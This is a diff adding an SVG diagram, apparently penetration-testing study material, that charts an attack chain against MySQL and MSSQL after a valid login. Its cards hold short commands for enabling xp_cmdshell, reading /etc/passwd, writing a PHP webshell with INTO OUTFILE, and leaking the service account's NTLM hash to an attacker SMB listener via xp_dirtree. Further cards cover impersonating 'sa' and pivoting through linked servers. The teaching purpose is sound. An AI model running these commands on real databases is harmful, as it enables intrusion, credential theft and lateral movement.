@@ -1,0 +1,104 @@
+<svg xmlns="http://www.w3.org/2000/svg" width="1500" height="840" viewBox="0 0 1500 840" font-family="DejaVu Sans, Arial, sans-serif">
+  <defs>
+    <marker id="arr3" markerWidth="12" markerHeight="12" refX="9" refY="6" orient="auto">
+      <path d="M0,0 L12,6 L0,12 Z" fill="#2dd4bf"/>
+    </marker>
+  </defs>
+  <rect width="1500" height="840" rx="24" fill="#0b1220"/>
+  <text x="56" y="58" fill="#f8fafc" font-size="34" font-weight="700">SQL attack chain — what one valid login can unlock</text>
+  <text x="56" y="92" fill="#94a3b8" font-size="19">MySQL (TCP/3306) and MSSQL (TCP/1433, UDP/1434) hold credentials, PII and business data. Privileges decide the path.</text>
+
+  <!-- Entry -->
+  <rect x="470" y="120" width="560" height="76" rx="14" fill="#111c33" stroke="#2dd4bf" stroke-width="2"/>
+  <text x="750" y="152" text-anchor="middle" fill="#5eead4" font-size="21" font-weight="700">Valid database login</text>
+  <text x="750" y="178" text-anchor="middle" fill="#cbd5e1" font-size="15">weak / blank password · reused creds · config file · anonymous access</text>
+
+  <!-- bus lines -->
+  <line x1="750" y1="196" x2="750" y2="214" stroke="#2dd4bf" stroke-width="2.5"/>
+  <line x1="223" y1="214" x2="1277" y2="214" stroke="#2dd4bf" stroke-width="2.5"/>
+  <line x1="223" y1="214" x2="223" y2="246" stroke="#2dd4bf" stroke-width="2.5" marker-end="url(#arr3)"/>
+  <line x1="579" y1="214" x2="579" y2="246" stroke="#2dd4bf" stroke-width="2.5" marker-end="url(#arr3)"/>
+  <line x1="935" y1="214" x2="935" y2="246" stroke="#2dd4bf" stroke-width="2.5" marker-end="url(#arr3)"/>
+  <line x1="1277" y1="214" x2="1277" y2="246" stroke="#2dd4bf" stroke-width="2.5" marker-end="url(#arr3)"/>
+
+  <!-- Row 1 cards: width 320, x 60, 414, 768, 1122 -> centers 220, 574, 928, 1282 -->
+  <g>
+    <rect x="64" y="252" width="318" height="196" rx="14" fill="#111c33" stroke="#2dd4bf" stroke-width="2"/>
+    <text x="84" y="286" fill="#5eead4" font-size="19" font-weight="700">1 · Read &amp; change data</text>
+    <text x="84" y="316" fill="#e2e8f0" font-size="14" font-family="DejaVu Sans Mono, monospace">SHOW DATABASES;</text>
+    <text x="84" y="338" fill="#e2e8f0" font-size="14" font-family="DejaVu Sans Mono, monospace">USE htbusers;</text>
+    <text x="84" y="360" fill="#e2e8f0" font-size="14" font-family="DejaVu Sans Mono, monospace">SHOW TABLES;</text>
+    <text x="84" y="382" fill="#e2e8f0" font-size="14" font-family="DejaVu Sans Mono, monospace">SELECT * FROM users;</text>
+    <text x="84" y="410" fill="#94a3b8" font-size="13">MSSQL: sysdatabases,</text>
+    <text x="84" y="430" fill="#94a3b8" font-size="13">INFORMATION_SCHEMA.TABLES, GO</text>
+  </g>
+
+  <g>
+    <rect x="418" y="252" width="318" height="196" rx="14" fill="#111c33" stroke="#f472b6" stroke-width="2"/>
+    <text x="438" y="286" fill="#f9a8d4" font-size="19" font-weight="700">2 · Execute commands</text>
+    <text x="438" y="316" fill="#e2e8f0" font-size="14" font-family="DejaVu Sans Mono, monospace">sp_configure 'show advanced</text>
+    <text x="438" y="336" fill="#e2e8f0" font-size="14" font-family="DejaVu Sans Mono, monospace">options', 1; RECONFIGURE;</text>
+    <text x="438" y="360" fill="#e2e8f0" font-size="14" font-family="DejaVu Sans Mono, monospace">sp_configure 'xp_cmdshell', 1;</text>
+    <text x="438" y="380" fill="#e2e8f0" font-size="14" font-family="DejaVu Sans Mono, monospace">xp_cmdshell 'whoami';</text>
+    <text x="438" y="410" fill="#94a3b8" font-size="13">MSSQL only, disabled by default,</text>
+    <text x="438" y="430" fill="#94a3b8" font-size="13">runs as the SQL service account</text>
+  </g>
+
+  <g>
+    <rect x="772" y="252" width="318" height="196" rx="14" fill="#111c33" stroke="#38bdf8" stroke-width="2"/>
+    <text x="792" y="286" fill="#7dd3fc" font-size="19" font-weight="700">3 · Read local files</text>
+    <text x="792" y="316" fill="#e2e8f0" font-size="14" font-family="DejaVu Sans Mono, monospace">SELECT * FROM OPENROWSET(</text>
+    <text x="792" y="336" fill="#e2e8f0" font-size="14" font-family="DejaVu Sans Mono, monospace">BULK N'C:\...\hosts',</text>
+    <text x="792" y="356" fill="#e2e8f0" font-size="14" font-family="DejaVu Sans Mono, monospace">SINGLE_CLOB) AS Contents;</text>
+    <text x="792" y="382" fill="#e2e8f0" font-size="14" font-family="DejaVu Sans Mono, monospace">SELECT LOAD_FILE("/etc/passwd");</text>
+    <text x="792" y="410" fill="#94a3b8" font-size="13">MySQL needs FILE privilege and a</text>
+    <text x="792" y="430" fill="#94a3b8" font-size="13">permitting secure_file_priv setting</text>
+  </g>
+
+  <g>
+    <rect x="1126" y="252" width="318" height="196" rx="14" fill="#111c33" stroke="#facc15" stroke-width="2"/>
+    <text x="1146" y="286" fill="#fde047" font-size="19" font-weight="700">4 · Write local files</text>
+    <text x="1146" y="316" fill="#e2e8f0" font-size="13" font-family="DejaVu Sans Mono, monospace">SELECT "&lt;?php ... ?&gt;" INTO</text>
+    <text x="1146" y="336" fill="#e2e8f0" font-size="13" font-family="DejaVu Sans Mono, monospace">OUTFILE '/var/www/html/x.php';</text>
+    <text x="1146" y="362" fill="#e2e8f0" font-size="14" font-family="DejaVu Sans Mono, monospace">MSSQL: sp_OACreate +</text>
+    <text x="1146" y="382" fill="#e2e8f0" font-size="14" font-family="DejaVu Sans Mono, monospace">sp_OAMethod (Ole Automation)</text>
+    <text x="1146" y="410" fill="#94a3b8" font-size="13">Write a webshell into a webroot</text>
+    <text x="1146" y="430" fill="#94a3b8" font-size="13">that the database can reach</text>
+  </g>
+
+  <!-- Row 2 cards: 3 cards width 400? Let's use width 400, x=60, 550, 1040 (gap 90), height 190 -->
+  <g>
+    <rect x="74" y="500" width="410" height="186" rx="14" fill="#111c33" stroke="#fb923c" stroke-width="2"/>
+    <text x="94" y="534" fill="#fdba74" font-size="19" font-weight="700">5 · Steal the service hash</text>
+    <text x="94" y="564" fill="#e2e8f0" font-size="14" font-family="DejaVu Sans Mono, monospace">EXEC master..xp_dirtree</text>
+    <text x="94" y="584" fill="#e2e8f0" font-size="14" font-family="DejaVu Sans Mono, monospace">'\\10.10.110.17\share\';</text>
+    <text x="94" y="612" fill="#94a3b8" font-size="13">MSSQL connects back to your SMB listener</text>
+    <text x="94" y="632" fill="#94a3b8" font-size="13">(Responder / impacket-smbserver) → NTLMv2</text>
+    <text x="94" y="652" fill="#94a3b8" font-size="13">hash of the SQL service account → crack or relay</text>
+  </g>
+
+  <g>
+    <rect x="544" y="500" width="412" height="186" rx="14" fill="#111c33" stroke="#a78bfa" stroke-width="2"/>
+    <text x="564" y="534" fill="#c4b5fd" font-size="19" font-weight="700">6 · Impersonate a login</text>
+    <text x="564" y="564" fill="#e2e8f0" font-size="14" font-family="DejaVu Sans Mono, monospace">SELECT SYSTEM_USER;</text>
+    <text x="564" y="584" fill="#e2e8f0" font-size="14" font-family="DejaVu Sans Mono, monospace">SELECT IS_SRVROLEMEMBER('sysadmin');</text>
+    <text x="564" y="604" fill="#e2e8f0" font-size="14" font-family="DejaVu Sans Mono, monospace">EXECUTE AS LOGIN = 'sa';</text>
+    <text x="564" y="632" fill="#94a3b8" font-size="13">Find logins via sys.server_permissions</text>
+    <text x="564" y="652" fill="#94a3b8" font-size="13">(permission_name = 'IMPERSONATE'), then REVERT.</text>
+  </g>
+
+  <g>
+    <rect x="1016" y="500" width="410" height="186" rx="14" fill="#111c33" stroke="#34d399" stroke-width="2"/>
+    <text x="1036" y="534" fill="#6ee7b7" font-size="19" font-weight="700">7 · Pivot via linked servers</text>
+    <text x="1036" y="564" fill="#e2e8f0" font-size="14" font-family="DejaVu Sans Mono, monospace">SELECT srvname, isremote</text>
+    <text x="1036" y="584" fill="#e2e8f0" font-size="14" font-family="DejaVu Sans Mono, monospace">FROM sysservers;</text>
+    <text x="1036" y="608" fill="#e2e8f0" font-size="14" font-family="DejaVu Sans Mono, monospace">EXECUTE('select system_user')</text>
+    <text x="1036" y="628" fill="#e2e8f0" font-size="14" font-family="DejaVu Sans Mono, monospace">AT [10.0.0.12\SQLEXPRESS];</text>
+    <text x="1036" y="652" fill="#94a3b8" font-size="13">Check whether the linked login is sysadmin</text>
+  </g>
+
+  <!-- Footer -->
+  <rect x="48" y="726" width="1404" height="82" rx="14" fill="#111c33" stroke="#334155"/>
+  <text x="72" y="760" fill="#f8fafc" font-size="17" font-weight="700">Privilege decides the path</text>
+  <text x="72" y="786" fill="#cbd5e1" font-size="15">MySQL: FILE privilege + secure_file_priv | MSSQL: sysadmin / xp_cmdshell enabled, IMPERSONATE, linked-server logins, Ole Automation.</text>
+</svg>
